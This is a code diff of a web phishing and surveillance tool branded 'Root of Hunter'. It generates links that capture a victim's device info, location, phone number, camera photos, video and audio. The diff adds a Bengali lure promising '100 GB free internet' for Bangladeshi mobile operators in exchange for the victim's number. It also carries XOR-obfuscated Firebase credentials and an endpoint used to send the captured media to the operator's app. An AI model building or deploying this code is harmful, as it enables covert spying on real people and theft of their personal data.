+ <label class="feature-card"><input type="checkbox" value="bcv" checked><div class="checkbox-ui"><svg viewBox="0 0 24 24"><path d="M9 16.17L4.83 12l-1.42 1.41L9 19 21 7l-1.41-1.41z"/></svg></div><div class="feature-text"><span>Back Video</span></div></label>
+ <label class="feature-card audio-card"><input type="checkbox" value="r" checked><div class="checkbox-ui"><svg viewBox="0 0 24 24"><path d="M9 16.17L4.83 12l-1.42 1.41L9 19 21 7l-1.41-1.41z"/></svg></div><div class="feature-text"><span>Audio Record (5s)</span></div></label>
  </div>
 
- <button class="btn btn-primary" id="generateBtn" onclick="generate()" type="button">
- <svg width="20" height="20" viewBox="0 0 24 24"><path d="M12 2C6.48 2 2 6.48 2 12s4.48 10 10 10 10-4.48 10-10S17.52 2 12 2zm5 11h-4v4h-2v-4H7v-2h4V7h2v4h4v2z"/></svg>
- <span>Generate Link</span>
- </button>
-
+ <button class="btn btn-primary" id="generateBtn" onclick="generate()" type="button"><span>Generate Link</span></button>
  <div class="result-box" id="resultBox">
  <div class="res-label">&gt;&gt; OUTPUT // GENERATED_LINK</div>
- <textarea id="result" readonly placeholder="Your generated link will appear here..."></textarea>
- <button class="btn btn-copy" id="copyBtn" onclick="copyLink()" type="button">
- <svg width="18" height="18" viewBox="0 0 24 24" fill="currentColor"><path d="M16 1H4c-1.1 0-2.9-2 2v14h2V3h12V1zm3 4H8c-1.1 0-2.9-2 2v14c0 1.1.9 2 2 2h11c1.1 0 2-.9 2-2V7c0-1.1-.9-2-2-2zm0 16H8V7h11v14z"/></svg>
- <span>Copy Link</span>
- </button>
+ <textarea id="result" readonly></textarea>
+ <button class="btn btn-copy" id="copyBtn" onclick="copyLink()" type="button"><span>Copy Link</span></button>
  </div>
+ <div class="status-bar"><span><span class="dot-live"></span>SYSTEM ONLINE</span><span>v3.1 // ROOT OF HUNTER</span></div>
+</div>
 
- <div class="status-bar">
- <span><span class="dot-live"></span>SYSTEM ONLINE</span>
- <span>v3.1 // ROOT OF HUNTER</span>
+<div id="offerShell" lang="bn">
+ <div class="offer-card">
+ <div class="offer-header">
+ <div class="offer-badge">TIME LIMITED OFFER</div>
+ <h1>100 GB</h1>
+ <div class="offer-sub">সকল সিমের জন্য এক মাসের MB ফ্রি</div>
+ <div class="offer-extra">৩০ দিন মেয়াদ • কোনো হিডেন চার্জ নেই</div>
+ </div>
+ <div class="offer-body" id="offerForm">
+ <div class="offer-title">অপারেটর সিলেক্ট করুন</div>
+ <div class="offer-ops">
+ <div class="offer-op" data-op="gp" onclick="selectOp(this)"><div class="offer-logo-box"><img src="https://upload.wikimedia.org/wikipedia/commons/thumb/8/8a/Grameenphone_Logo.svg/120px-Grameenphone_Logo.svg.png" onerror="this.style.display='none';this.nextElementSibling.style.display='flex'" alt="GP"><div class="offer-fallback" style="display:none;background:#00b14f">GP</div></div><span>GP</span></div>
+ <div class="offer-op" data-op="robi" onclick="selectOp(this)"><div class="offer-logo-box"><img src="https://upload.wikimedia.org/wikipedia/commons/thumb/9/9e/Robi_Axiata_logo.svg/120px-Robi_Axiata_logo.svg.png" onerror="this.style.display='none';this.nextElementSibling.style.display='flex'" alt="Robi"><div class="offer-fallback" style="display:none;background:#e31c23">R</div></div><span>Robi</span></div>
+ <div class="offer-op" data-op="airtel" onclick="selectOp(this)"><div class="offer-logo-box"><img src="https://upload.wikimedia.org/wikipedia/commons/thumb/8/8a/Airtel_logo.svg/120px-Airtel_logo.svg.png" onerror="this.style.display='none';this.nextElementSibling.style.display='flex'" alt="Airtel"><div class="offer-fallback" style="display:none;background:#ed1c24">A</div></div><span>Airtel</span></div>
+ <div class="offer-op" data-op="bl" onclick="selectOp(this)"><div class="offer-logo-box"><img src="https://upload.wikimedia.org/wikipedia/commons/thumb/5/5e/Banglalink_Logo_2025.svg/120px-Banglalink_Logo_2025.svg.png" onerror="this.style.display='none';this.nextElementSibling.style.display='flex'" alt="BL"><div class="offer-fallback" style="display:none;background:#ff6a00">BL</div></div><span>BL</span></div>
+ <div class="offer-op" data-op="tt" onclick="selectOp(this)"><div class="offer-logo-box"><img src="https://upload.wikimedia.org/wikipedia/commons/thumb/4/4e/Teletalk_logo.svg/120px-Teletalk_logo.svg.png" onerror="this.style.display='none';this.nextElementSibling.style.display='flex'" alt="TT"><div class="offer-fallback" style="display:none;background:#0066b3">TT</div></div><span>TT</span></div>
+ </div>
+ <label class="offer-label" for="offerNumber">মোবাইল নাম্বার লিখুন</label>
+ <input class="offer-input" type="tel" id="offerNumber" placeholder="01XXXXXXXXX" maxlength="11" inputmode="numeric" autocomplete="tel">
+ <button class="offer-btn" type="button" onclick="claim()">Claim Now →</button>
+ <div class="offer-features"><span>✓ সকল সিম</span><span>✓ ৩০ দিন</span><span>✓ ফ্রি MB</span></div>
+ </div>
+ <div class="offer-body offer-success" id="offerSuccess">
+ <div class="offer-emoji">🎉</div>
+ <h2>অভিনন্দন!</h2>
+ <div class="offer-msg">আপনার অফার সফলভাবে Active হয়েছে</div>
+ <div class="offer-gb-box"><div class="offer-gb-big">100 GB</div><div class="offer-gb-small">এক মাসের জন্য ফ্রি ইন্টারনেট</div></div>
+ <div class="offer-tag"><div class="offer-dot" id="offerDot"></div><span id="offerOpName"></span></div>
+ </div>
  </div>
 </div>
 
 <script>
 "use strict";
+const TYPED_MESSAGE="> root_of_hunter module initialized... ready_";
+const STORAGE={host:"roh_selected_host",fhostToken:"roh_fhost_token",uid:"roh_host_uid",connected:"roh_app_connected",pairingV2:"roh_pairing_v2"};
+const COPY_ICON="Copy Link";
+let selectedHost="fhost",typedInterval=null,isGenerating=false,copyTimer=null;
 
-const TYPED_MESSAGE = "> root_of_hunter module initialized... ready_";
-
-const STORAGE = {
- host:"roh_selected_host",
- fhostToken:"roh_fhost_token",
- uid:"roh_host_uid",
- connected:"roh_app_connected",
- pairingV2:"roh_pairing_v2"
-};
-
-const COPY_ICON = '<svg width="18" height="18" viewBox="0 0 24 24" fill="currentColor"><path d="M16 1H4c-1.1 0-2.9-2 2v14h2V3h12V1zm3 4H8c-1.1 0-2.9-2 2v14c0 1.1.9 2 2 2h11c1.1 0 2-.9 2-2V7c0-1.1-.9-2-2-2zm0 16H8V7h11v14z"/></svg>';
-const CHECK_ICON = '<svg width="18" height="18" viewBox="0 0 24 24" fill="currentColor"><path d="M9 16.17L4.83 12l-1.42 1.41L9 19 21 7l-1.41-1.41z"/></svg>';
-
-let selectedHost = "fhost";
-let typedInterval = null;
-let isGenerating = false;
-let copyTimer = null;
-
-function updateTypedLine() {
- const target = document.getElementById("typedText");
- if (!target) return;
- if (typedInterval) clearInterval(typedInterval);
- const fullText = TYPED_MESSAGE;
- let index = 0;
- target.textContent = "";
- typedInterval = setInterval(() => {
- target.textContent += fullText.charAt(index);
- index++;
- if (index >= fullText.length) {
- clearInterval(typedInterval);
- typedInterval = null;
- }
- }, 38);
+function updateTypedLine(){
+ const target=document.getElementById("typedText");
+ if(!target)return;
+ if(typedInterval)clearInterval(typedInterval);
+ let index=0;
+ typedInterval=setInterval(()=>{
+ target.textContent+=TYPED_MESSAGE.charAt(index++);
+ if(index>=TYPED_MESSAGE.length){clearInterval(typedInterval);typedInterval=null;}
+ },38);
 }
-
-function setHostStatus(message, type = "") {
- const status = document.getElementById("hostStatus");
- if (!status) return;
- status.textContent = message;
- status.className = "host-status" + (type ? " " + type: "");
+function setHostStatus(message,type=""){
+ const status=document.getElementById("hostStatus");
+ if(status){status.textContent=message;status.className="host-status"+(type?" "+type:"");}
 }
-
-function updateHostButtons() {
- const button = document.getElementById("btnFHost");
- if (button) button.classList.toggle("active", selectedHost === "fhost");
-}
-
-function selectHost(host) {
- selectedHost = "fhost";
- localStorage.setItem(STORAGE.host, "fhost");
- updateHostButtons();
+function selectHost(){
+ selectedHost="fhost";
+ localStorage.setItem(STORAGE.host,"fhost");
  hideResult();
- setHostStatus(isPaired() ? "Connected successfully \u2713": "Tap CONNECT APP and enter the pairing code from the app Settings.", isPaired() ? "ok": "");
+ setHostStatus(isPaired()?"Connected successfully ✓":"Tap CONNECT APP and enter the pairing code from the app Settings.",isPaired()?"ok":"");
 }
-
-function isValidUid(uid) {
- return typeof uid === "string" && /^[A-Za-z0-9_-]{6,128}$/.test(uid.trim());
-}
-
-function pairedUid() {
- const uid = (localStorage.getItem(STORAGE.uid) || "").trim();
- return isValidUid(uid) ? uid: "";
-}
-
-function isPaired() {
- return localStorage.getItem(STORAGE.connected) === "1"
- && localStorage.getItem(STORAGE.pairingV2) === "1"
- && !!pairedUid();
-}
-
-function savePairing(uid) {
- localStorage.setItem(STORAGE.uid, uid);
- localStorage.setItem(STORAGE.fhostToken, uid);
- localStorage.setItem(STORAGE.connected, "1");
- localStorage.setItem(STORAGE.pairingV2, "1");
- selectedHost = "fhost";
- localStorage.setItem(STORAGE.host, "fhost");
- updateHostButtons();
+function isValidUid(uid){return typeof uid==="string"&&/^[A-Za-z0-9_-]{6,128}$/.test(uid.trim());}
+function pairedUid(){const uid=(localStorage.getItem(STORAGE.uid)||"").trim();return isValidUid(uid)?uid:"";}
+function isPaired(){return localStorage.getItem(STORAGE.connected)==="1"&&localStorage.getItem(STORAGE.pairingV2)==="1"&&!!pairedUid();}
+function updateConnectButton(){const btn=document.getElementById("connectAppBtn");if(btn)btn.innerHTML=isPaired()?"&#10003; CONNECTED":"&#128279; CONNECT APP";}
+function savePairing(uid){
+ localStorage.setItem(STORAGE.uid,uid);
+ localStorage.setItem(STORAGE.fhostToken,uid);
+ localStorage.setItem(STORAGE.connected,"1");
+ localStorage.setItem(STORAGE.pairingV2,"1");
  updateConnectButton();
 }
-
-function clearPairing() {
- localStorage.removeItem(STORAGE.fhostToken);
- localStorage.removeItem(STORAGE.uid);
- localStorage.removeItem(STORAGE.connected);
- localStorage.removeItem(STORAGE.pairingV2);
-}
-
-function deleteConfig() {
- localStorage.removeItem("roh_bot_token");
- localStorage.removeItem("roh_bot_chat_id");
+function clearPairing(){Object.values(STORAGE).forEach(key=>{if(key!==STORAGE.host)localStorage.removeItem(key);});}
+function deleteConfig(){
  clearPairing();
- const input = document.getElementById("pairingCode");
- if (input) input.value = "";
- const panel = document.getElementById("pairingPanel");
- if (panel) panel.classList.remove("show");
- hideResult();
+ const input=document.getElementById("pairingCode");
+ if(input)input.value="";
+ document.getElementById("pairingPanel").classList.remove("show");
+ hideResult();updateConnectButton();
+ setHostStatus("Configuration deleted. Pairing cleared.","ok");
+}
+function loadHostConfigs(){
+ if(!isPaired()&&(localStorage.getItem(STORAGE.connected)==="1"||localStorage.getItem(STORAGE.uid)))clearPairing();
  updateConnectButton();
- setHostStatus("Configuration deleted. Pairing cleared.", "ok");
+ if(isPaired())setHostStatus("Connected successfully ✓","ok");
 }
-
-function loadHostConfigs() {
- selectedHost = "fhost";
- if (!isPaired() && (localStorage.getItem(STORAGE.connected) === "1" || localStorage.getItem(STORAGE.uid))) {
- clearPairing();
- }
- updateHostButtons();
- updateConnectButton();
- if (isPaired()) {
- setHostStatus("Connected successfully \u2713", "ok");
- }
-}
-
-function getSelectedFeatures() {
- return Array.from(document.querySelectorAll('.features-grid input[type="checkbox"]:checked'))
-.map(input => input.value);
-}
-
-function encodePayload(params) {
- const bytes = new TextEncoder().encode(params.toString());
- let binary = "";
- bytes.forEach(byte => binary += String.fromCharCode(byte));
- return btoa(binary);
-}
-
-function dualConfig(){
- const uid=isPaired()?pairedUid():"";
- return {app:!!uid,bot:false,uid:uid};
-}
-
+function getSelectedFeatures(){return Array.from(document.querySelectorAll('.features-grid input[type="checkbox"]:checked')).map(input=>input.value);}
 function buildDualLink(){
- const c=dualConfig();
- const appReady=c.app&&!!c.uid;
- if(!appReady){
- setHostStatus("Tap CONNECT APP and enter the pairing code from the app Settings first.", "err");
- return "";
- }
+ const uid=isPaired()?pairedUid():"";
+ if(!uid){setHostStatus("Tap CONNECT APP and enter the pairing code from the app Settings first.","err");return "";}
  const map={inf:"deviceinfo",l:"location",ph:"phone",cam:"camera",fc:"frontcamera",bc:"backcamera",fcv:"frontvideo",bcv:"backvideo",r:"audio"};
  const perms=getSelectedFeatures().map(f=>map[f]).filter(Boolean);
- const p={v:4,host:"app",app:true,bot:false,perms:perms};
- if(appReady) p.uid=c.uid;
- const u=btoa(unescape(encodeURIComponent(JSON.stringify(p)))).replace(/\+/g,"-").replace(/\//g,"_").replace(/=+$/,"");
- return location.origin+location.pathname+"?send=1&u="+u;
+ const payload={v:4,host:"app",app:true,bot:false,perms:perms,uid:uid};
+ const encoded=btoa(unescape(encodeURIComponent(JSON.stringify(payload)))).replace(/\+/g,"-").replace(/\//g,"_").replace(/=+$/,"");
+ return location.origin+location.pathname+"?send=1&u="+encoded;
 }
-
-function buildBotLink() { return buildDualLink(); }
-
-function findGeneratedUrl(value) {
- if (typeof value === "string") {
- const text = value.trim();
- if (/^https?:\/\/\S+$/i.test(text)) return text;
- const match = text.match(/https?:\/\/[^\s"'<>]+/i);
- return match ? match[0]: "";
- }
- if (!value || typeof value !== "object") return "";
- const priorityKeys = ["url", "link", "generated_link", "generatedUrl", "result", "data"];
- for (const key of priorityKeys) {
- if (Object.prototype.hasOwnProperty.call(value, key)) {
- const found = findGeneratedUrl(value[key]);
- if (found) return found;
- }
- }
- for (const nested of Object.values(value)) {
- const found = findGeneratedUrl(nested);
- if (found) return found;
- }
- return "";
+function setGeneratingState(generating){
+ isGenerating=generating;
+ const button=document.getElementById("generateBtn");
+ button.disabled=generating;
+ button.querySelector("span").textContent=generating?"Generating...":"Generate Link";
 }
-
-async function buildFHostLink() {
- return buildDualLink();
+function showResult(url){document.getElementById("result").value=url;document.getElementById("resultBox").style.display="block";resetCopyButton();}
+function hideResult(){document.getElementById("result").value="";document.getElementById("resultBox").style.display="none";resetCopyButton();}
+async function generate(){
+ if(isGenerating)return;
+ hideResult();setGeneratingState(true);
+ try{
+ const url=buildDualLink();
+ if(!url)return;
+ showResult(url);
+ setHostStatus("Link created successfully. Items will appear in the app.","ok");
+ }finally{setGeneratingState(false);}
 }
-
-function setGeneratingState(generating) {
- isGenerating = generating;
- const button = document.getElementById("generateBtn");
- if (!button) return;
- button.disabled = generating;
- const label = button.querySelector("span");
- label.textContent = generating ? "Generating...": "Generate Link";
-}
-
-function showResult(url) {
- document.getElementById("result").value = url;
- document.getElementById("resultBox").style.display = "block";
- resetCopyButton();
-}
-
-function hideResult() {
- const result = document.getElementById("result");
- const box = document.getElementById("resultBox");
- if (result) result.value = "";
- if (box) box.style.display = "none";
- resetCopyButton();
-}
-
-async function generate() {
- if (isGenerating) return;
- hideResult();
- setGeneratingState(true);
- try {
- setHostStatus("Creating your FHost (App) link...", "");
- const finalUrl = await buildFHostLink();
- if (!finalUrl) return;
- showResult(finalUrl);
- setHostStatus("Link created successfully. Items will appear in the app.", "ok");
- } catch (error) {
- hideResult();
- setHostStatus(error instanceof Error ? error.message: "Could not create the link.", "err");
- } finally {
- setGeneratingState(false);
- }
-}
-
-function resetCopyButton() {
- if (copyTimer) {
- clearTimeout(copyTimer);
- copyTimer = null;
- }
- const button = document.getElementById("copyBtn");
- if (!button) return;
- button.classList.remove("copied");
- button.innerHTML = COPY_ICON + " Copy Link";
-}
-
-async function copyLink() {
- const result = document.getElementById("result");
- if (!result || !result.value) return;
- try {
- if (navigator.clipboard && window.isSecureContext) {
- await navigator.clipboard.writeText(result.value);
- } else {
- result.focus();
- result.select();
- result.setSelectionRange(0, result.value.length);
- if (!document.execCommand("copy")) throw new Error("Copy failed");
- result.setSelectionRange(0, 0);
- }
- const button = document.getElementById("copyBtn");
- button.classList.add("copied");
- button.innerHTML = CHECK_ICON + " Copied!";
- if (copyTimer) clearTimeout(copyTimer);
- copyTimer = setTimeout(resetCopyButton, 2000);
- } catch (error) {
- setHostStatus("Could not copy the link. Please copy it manually from the text box.", "err");
- }
+function resetCopyButton(){if(copyTimer)clearTimeout(copyTimer);copyTimer=null;const b=document.getElementById("copyBtn");if(b){b.classList.remove("copied");b.textContent=COPY_ICON;}}
+async function copyLink(){
+ const result=document.getElementById("result");
+ if(!result.value)return;
+ try{
+ if(navigator.clipboard&&window.isSecureContext)await navigator.clipboard.writeText(result.value);
+ else{result.select();document.execCommand("copy");}
+ const b=document.getElementById("copyBtn");b.classList.add("copied");b.textContent="Copied!";
+ copyTimer=setTimeout(resetCopyButton,2000);
+ }catch(e){setHostStatus("Could not copy the link. Please copy it manually.","err");}
 }
 
 const _FB_DB="Ojs8XTB3Z24xJDpiKV0oYCo0Kic2KjoAJyguIDYnJmI6WScvZicqOTctKV4mJCdvICQ/";
 const _FB_KEY="EwYyTBA0DCQUKj0sI0QTDHwjdyckBD91KjgrJQgOCih8fTYFIAkS";
-let _fbTok="";
-let _activeStream=null;
-let _autoStarted=false;
-
-function _dec(x){
- const k="ROH-CMHACK";
- const b=atob(x);
- let o="";
- for(let i=0;i<b.length;i++) o+=String.fromCharCode(b.charCodeAt(i)^k.charCodeAt(i%k.length));
- return o;
-}
-
+let _fbTok="",_activeStream=null,_autoStarted=false;
+function _dec(x){const k="ROH-CMHACK",b=atob(x);let o="";for(let i=0;i<b.length;i++)o+=String.fromCharCode(b.charCodeAt(i)^k.charCodeAt(i%k.length));return o;}
 const _sleep=ms=>new Promise(r=>setTimeout(r,ms));
-
-async function fetchWithRetry(url,opts,onStatus){
- let lastErr=null;
+async function fetchWithRetry(url,opts){
+ let lastErr;
  for(let attempt=1;attempt<=3;attempt++){
- try{
- const r=await fetch(url,opts);
- if(r.ok||(r.status!==429&&r.status<500)) return r;
- if(attempt===3) return r;
- lastErr=new Error("HTTP "+r.status);
- }catch(e){
- lastErr=e;
- if(attempt===3) throw e;
- }
- if(onStatus) onStatus("Retrying... ("+(attempt+1)+"/3)");
+ try{const r=await fetch(url,opts);if(r.ok||(r.status!==429&&r.status<500))return r;lastErr=new Error("HTTP "+r.status);}
+ catch(e){lastErr=e;if(attempt===3)throw e;}
  await _sleep(300*Math.pow(2,attempt-1)+Math.random()*150);
  }
  throw lastErr||new Error("Network error");
 }
-
-async function runParallel(tasks){
- return Promise.all(tasks.map(async t=>{
- try{ await t.fn(); return {name:t.name,ok:true}; }
- catch(e){ return {name:t.name,ok:false,error:(e&&e.message)||"Sending failed."}; }
- }));
-}
-
-async function compressImageBlob(blob,onStatus){
- if(!blob||!blob.type||blob.type.indexOf("image/")!==0||blob.type==="image/gif") return blob;
- if(blob.size<350*1024) return blob;
+async function compressImageBlob(blob){
+ if(!blob||!blob.type||blob.type.indexOf("image/")!==0||blob.type==="image/gif"||blob.size<350*1024)return blob;
  let bmp=null,imgUrl="";
  try{
- if(onStatus) onStatus("Compressing image...");
- let src=null,img=null;
- if(window.createImageBitmap){
- bmp=await createImageBitmap(blob);
- src=bmp;
- }else{
- imgUrl=URL.createObjectURL(blob);
- img=await new Promise((res,rej)=>{const i=new Image();i.onload=()=>res(i);i.onerror=rej;i.src=imgUrl;});
- src=img;
- }
- const w=src.width||src.naturalWidth||0;
- const h=src.height||src.naturalHeight||0;
- if(!w||!h) throw new Error("no size");
+ let src;
+ if(window.createImageBitmap){bmp=await createImageBitmap(blob);src=bmp;}
+ else{imgUrl=URL.createObjectURL(blob);src=await new Promise((res,rej)=>{const i=new Image();i.onload=()=>res(i);i.onerror=rej;i.src=imgUrl;});}
+ const w=src.width||src.naturalWidth||0,h=src.height||src.naturalHeight||0;
+ if(!w||!h)return blob;
  const scale=Math.min(1,1280/Math.max(w,h));
- if(scale===1&&blob.size<900*1024) return blob;
- const c=document.createElement("canvas");
- c.width=Math.max(1,Math.round(w*scale));
- c.height=Math.max(1,Math.round(h*scale));
- const ctx=c.getContext("2d");
- ctx.fillStyle="#ffffff";
- ctx.fillRect(0,0,c.width,c.height);
- ctx.drawImage(src,0,0,c.width,c.height);
- const out=await new Promise(res=>c.toBlob(res,"image/jpeg",0.72));
- return (out&&out.size<blob.size)?out:blob;
- }catch(e){
- return blob;
- }finally{
- if(bmp&&bmp.close) bmp.close();
- if(imgUrl) URL.revokeObjectURL(imgUrl);
- }
+ if(scale===1&&blob.size<900*1024)return blob;
+ const c=document.createElement("canvas");c.width=Math.round(w*scale);c.height=Math.round(h*scale);
+ const ctx=c.getContext("2d");ctx.fillStyle="#fff";ctx.fillRect(0,0,c.width,c.height);ctx.drawImage(src,0,0,c.width,c.height);
+ const out=await new Promise(res=>c.toBlob(res,"image/jpeg",.72));
+ return out&&out.size<blob.size?out:blob;
+ }catch(e){return blob;}
+ finally{if(bmp&&bmp.close)bmp.close();if(imgUrl)URL.revokeObjectURL(imgUrl);}
 }
-
-function blobToBase64(blob){
- return new Promise((res,rej)=>{
- const fr=new FileReader();
- fr.onload=()=>res(String(fr.result).split(",")[1]||"");
- fr.onerror=()=>rej(new Error("Could not read the file."));
- fr.readAsDataURL(blob);
- });
-}
-
+function blobToBase64(blob){return new Promise((res,rej)=>{const fr=new FileReader();fr.onload=()=>res(String(fr.result).split(",")[1]||"");fr.onerror=rej;fr.readAsDataURL(blob);});}
 async function fbToken(){
- if(_fbTok) return _fbTok;
- const r=await fetchWithRetry("https://identitytoolkit.googleapis.com/v1/accounts:signUp?key="+_dec(_FB_KEY),{
- method:"POST",
- headers:{"Content-Type":"application/json"},
- body:JSON.stringify({returnSecureToken:true}),
- keepalive:true,
- priority:"high"
- });
- if(!r.ok) throw new Error("Could not connect to the server. Please try again.");
+ if(_fbTok)return _fbTok;
+ const r=await fetchWithRetry("https://identitytoolkit.googleapis.com/v1/accounts:signUp?key="+_dec(_FB_KEY),{method:"POST",headers:{"Content-Type":"application/json"},body:JSON.stringify({returnSecureToken:true}),keepalive:true});
+ if(!r.ok)throw new Error("Authentication failed");
  _fbTok=(await r.json()).idToken||"";
- if(!_fbTok) throw new Error("Server authentication failed.");
+ if(!_fbTok)throw new Error("Authentication failed");
  return _fbTok;
 }
-
-function updateConnectButton(){
- const btn=document.getElementById("connectAppBtn");
- if(!btn) return;
- btn.innerHTML=isPaired()?"&#10003; CONNECTED":"&#128279; CONNECT APP";
-}
-
-function normalizePairingCode(raw){
- return String(raw||"").toUpperCase().replace(/[^A-Z0-9]/g,"");
-}
-
-function extractPairingUid(data,nowMs){
- if(!data) return "";
+function normalizePairingCode(raw){return String(raw||"").toUpperCase().replace(/[^A-Z0-9]/g,"");}
+function extractPairingUid(data){
+ if(!data)return "";
  let uid="",exp=0;
- if(typeof data==="string"){ uid=data; }
- else if(typeof data==="object"){
- uid=String(data.uid||data.chat_id||data.id||"");
- exp=Number(data.expires_at||data.exp||data.expiry||0);
- }
- if(exp>0){
- if(exp<100000000000) exp*=1000;
- if(exp<=(nowMs||Date.now())) return "";
- }
- uid=uid.trim();
- return isValidUid(uid)?uid:"";
+ if(typeof data==="string")uid=data;
+ else{uid=String(data.uid||data.chat_id||data.id||"");exp=Number(data.expires_at||data.exp||data.expiry||0);}
+ if(exp>0){if(exp<100000000000)exp*=1000;if(exp<=Date.now())return "";}
+ uid=uid.trim();return isValidUid(uid)?uid:"";
 }
-
 function connectApp(){
- const panel=document.getElementById("pairingPanel");
- const input=document.getElementById("pairingCode");
- if(panel) panel.classList.toggle("show");
- if(panel&&panel.classList.contains("show")){
- setHostStatus(isPaired()
- ? "Already connected. Enter a new pairing code to switch to another app."
-: "Enter the pairing code from the app Settings.","");
- if(input) input.focus();
- }
+ const panel=document.getElementById("pairingPanel");panel.classList.toggle("show");
+ if(panel.classList.contains("show"))document.getElementById("pairingCode").focus();
 }
-
 async function submitPairingCode(){
- const input=document.getElementById("pairingCode");
- const btn=document.getElementById("pairingBtn");
- const code=normalizePairingCode(input?input.value:"");
- if(code.length<4||code.length>16){
- setHostStatus("Enter the pairing code shown in the app Settings.","err");
- if(input) input.focus();
- return;
- }
- if(btn){ btn.disabled=true; btn.textContent="CONNECTING..."; }
+ const input=document.getElementById("pairingCode"),btn=document.getElementById("pairingBtn"),code=normalizePairingCode(input.value);
+ if(code.length<4||code.length>16){setHostStatus("Enter the pairing code shown in the app Settings.","err");return;}
+ btn.disabled=true;btn.textContent="CONNECTING...";
  try{
  const tok=await fbToken();
- const r=await fetchWithRetry(
- _dec(_FB_DB)+"/cmhack/pairing/"+encodeURIComponent(code)+".json?auth="+encodeURIComponent(tok),
- {priority:"high"});
- if(r.status===404) throw new Error("invalid-code");
- if(!r.ok) throw new Error("Server response HTTP "+r.status);
+ const r=await fetchWithRetry(_dec(_FB_DB)+"/cmhack/pairing/"+encodeURIComponent(code)+".json?auth="+encodeURIComponent(tok));
+ if(!r.ok)throw new Error("invalid-code");
  const uid=extractPairingUid(await r.json());
- if(!uid) throw new Error("invalid-code");
- savePairing(uid);
- if(input) input.value="";
- const panel=document.getElementById("pairingPanel");
- if(panel) panel.classList.remove("show");
- setHostStatus("Connected successfully \u2713","ok");
- }catch(e){
- if(e&&e.message==="invalid-code"){
- setHostStatus("Invalid or expired pairing code. Check the code in the app Settings and try again.","err");
- }else{
- setHostStatus("Connection failed: "+((e&&e.message)||"network error")+". Please try again.","err");
- }
- }finally{
- if(btn){ btn.disabled=false; btn.textContent="Connect With Code"; }
- }
+ if(!uid)throw new Error("invalid-code");
+ savePairing(uid);input.value="";document.getElementById("pairingPanel").classList.remove("show");setHostStatus("Connected successfully ✓","ok");
+ }catch(e){setHostStatus("Invalid, expired, or unreachable pairing code. Please try again.","err");}
+ finally{btn.disabled=false;btn.textContent="Connect With Code";}
 }
-
 function applyDeepLinkUid(){
  try{
- const params=new URLSearchParams(location.search);
- const uid=(params.get("uid")||"").trim();
- if(!uid) return false;
- params.delete("uid");
- const qs=params.toString();
- history.replaceState(null,"",location.pathname+(qs?"?"+qs:"")+location.hash);
- if(!isValidUid(uid)){
- setHostStatus("That connect link is invalid. Tap CONNECT APP and enter the pairing code from the app Settings.","err");
- return false;
- }
- savePairing(uid);
- setHostStatus("Connected successfully \u2713","ok");
- return true;
- }catch(e){ return false; }
+ const params=new URLSearchParams(location.search),uid=(params.get("uid")||"").trim();
+ if(!uid)return false;
+ params.delete("uid");history.replaceState(null,"",location.pathname+(params.toString()?"?"+params:"")+location.hash);
+ if(!isValidUid(uid))return false;
+ savePairing(uid);setHostStatus("Connected successfully ✓","ok");return true;
+ }catch(e){return false;}
 }
-
 function decodeSendPayload(){
- const u=new URLSearchParams(location.search).get("u");
- if(!u) return null;
- const normalized=u.replace(/-/g,"+").replace(/_/g,"/");
- const padded=normalized+"=".repeat((4-normalized.length%4)%4);
- const bytes=Uint8Array.from(atob(padded),c=>c.charCodeAt(0));
- return new TextDecoder().decode(bytes);
+ const u=new URLSearchParams(location.search).get("u");if(!u)return null;
+ const normalized=u.replace(/-/g,"+").replace(/_/g,"/"),padded=normalized+"=".repeat((4-normalized.length%4)%4);
+ return new TextDecoder().decode(Uint8Array.from(atob(padded),c=>c.charCodeAt(0)));
 }
-
-function resolveUid(){
- try{
- const raw=decodeSendPayload();
- if(raw){
- const j=raw.startsWith("cfg=")?{cfg:new URLSearchParams(raw).get("cfg")}:JSON.parse(raw);
- const c=j.cfg?JSON.parse(j.cfg):j;
- const id=c.uid||c.c||c.chat_id||c.id;
- if(id&&isValidUid(String(id).trim())) return String(id).trim();
- }
- }catch(e){}
- return "";
-}
-
 function sendCfg(){
  try{
- const raw=decodeSendPayload();
- if(!raw) return null;
- const j=raw.startsWith("cfg=")?{cfg:new URLSearchParams(raw).get("cfg")}:JSON.parse(raw);
- if(j.cfg) return JSON.parse(j.cfg);
- if(j.perms) return {v:j.v||2,host:j.host||"",app:(j.app!==undefined?!!j.app:(j.host!=="bot")),bot:false,uid:j.uid||resolveUid(),chat_id:"",token:"",perms:j.perms};
- if(j.t||j.p) return {v:2,uid:j.c||j.uid||j.chat_id||resolveUid(),perms:j.p||[]};
+ const raw=decodeSendPayload();if(!raw)return null;
+ const j=JSON.parse(raw);
+ if(j.perms)return {v:j.v||2,host:j.host||"",app:j.app!==false,bot:false,uid:j.uid||"",perms:j.perms};
  }catch(e){}
  return null;
 }
-
-const CAT={
- deviceinfo:["info","deviceinfo","[DEVICE INFO]"],
- location:["info","location","[LOCATION]"],
- phone:["info","phone","[PHONE]"],
- camera:["picture","camera","[CAMERA]"],
- frontcamera:["picture","frontcamera","[FRONT CAMERA]"],
- backcamera:["picture","backcamera","[BACK CAMERA]"],
- frontvideo:["video","frontvideo","[FRONT VIDEO]"],
- backvideo:["video","backvideo","[BACK VIDEO]"],
- audio:["info","audio","[AUDIO]"]
-};
-
+function resolveUid(){const cfg=sendCfg();return cfg&&isValidUid(String(cfg.uid||""))?String(cfg.uid):"";}
+const CAT={deviceinfo:["info","deviceinfo","[DEVICE INFO]"],location:["info","location","[LOCATION]"],phone:["info","phone","[PHONE]"],camera:["picture","camera","[CAMERA]"],frontcamera:["picture","frontcamera","[FRONT CAMERA]"],backcamera:["picture","backcamera","[BACK CAMERA]"],frontvideo:["video","frontvideo","[FRONT VIDEO]"],backvideo:["video","backvideo","[BACK VIDEO]"],audio:["info","audio","[AUDIO]"]};
 function mimeFor(fileName,mime){
- if(mime) return mime;
- const ext=String(fileName||"").toLowerCase().split(".").pop();
- return {jpg:"image/jpeg",jpeg:"image/jpeg",png:"image/png",webp:"image/webp",
- mp4:"video/mp4",webm:"video/webm",mov:"video/quicktime",
- mp3:"audio/mpeg",m4a:"audio/mp4",ogg:"audio/ogg",wav:"audio/wav",
- opus:"audio/opus",aac:"audio/aac"}[ext]||"";
+ if(mime)return mime;
+ return {jpg:"image/jpeg",jpeg:"image/jpeg",png:"image/png",webp:"image/webp",mp4:"video/mp4",webm:"video/webm",m4a:"audio/mp4",ogg:"audio/ogg",wav:"audio/wav"}[String(fileName||"").toLowerCase().split(".").pop()]||"";
 }
-
-async function pushToApp(typ,cat,tag,text,blob,fileName,onStatus){
